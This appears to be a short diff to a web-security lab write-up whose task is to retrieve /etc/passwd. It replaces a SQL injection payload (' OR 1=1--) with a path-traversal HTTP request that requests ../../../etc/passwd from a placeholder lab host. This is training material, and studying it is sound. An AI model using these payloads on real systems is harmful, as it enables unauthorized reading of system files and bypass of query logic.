@@ -23,5 +23,7 @@ To solve the lab, retrieve the contents of the /etc/passwd file.
 
 
 ## 4. Payload
-```sql
-' OR 1=1--
+### HTTP Request
+```http
+GET /image?filename=../../../etc/passwd HTTP/2
+Host: YOUR-LAB-ID.web-security-academy.net
